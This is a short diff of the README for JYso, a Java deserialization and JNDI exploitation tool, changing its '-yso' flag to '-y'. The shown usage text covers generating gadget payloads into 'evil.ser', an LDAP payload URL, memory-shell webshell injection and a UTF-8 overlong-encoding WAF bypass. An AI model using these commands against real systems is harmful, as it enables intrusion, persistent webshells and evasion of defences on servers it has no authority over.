@@ -331,7 +331,7 @@ ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscoll
 ## 1.5 Gadget
 
 ```text7
-[root]#~  Usage: java -jar JYso-[version].jar -yso -g [payload] -p [command] [options]
+[root]#~  Usage: java -jar JYso-[version].jar -y -g [payload] -p [command] [options]
 [root]#~  Available payload types:
      Payload                                     Authors                                Dependencies                                                                                                                                                                        
      -------                                     -------                                ------------                                                                                                                                                                        
@@ -438,10 +438,10 @@ usage: JYso-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg>] [-f 
  -rh,--rhino                                 使用Rhino Engine 把内存马代码转换为JS
  -u,--url <arg>                              MemoryShell绑定url模式，默认[/QI4L]
  -utf,--utf8-Overlong-Encoding               UTF-8 Overlong Encoding Bypass waf
- -yso,--ysoserial <arg>                      Java deserialization
+ -y,--ysoserial <arg>                        Java deserialization
 
 
-Recommended Usage: -yso -g [payload] -p '[command]' -dt 1 -dl 50000 -o -i -f evil.ser
+Recommended Usage: -y -g [payload] -p '[command]' -dt 1 -dl 50000 -o -i -f evil.ser
 If you want your payload being extremely short，you could just use:
 java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 ```
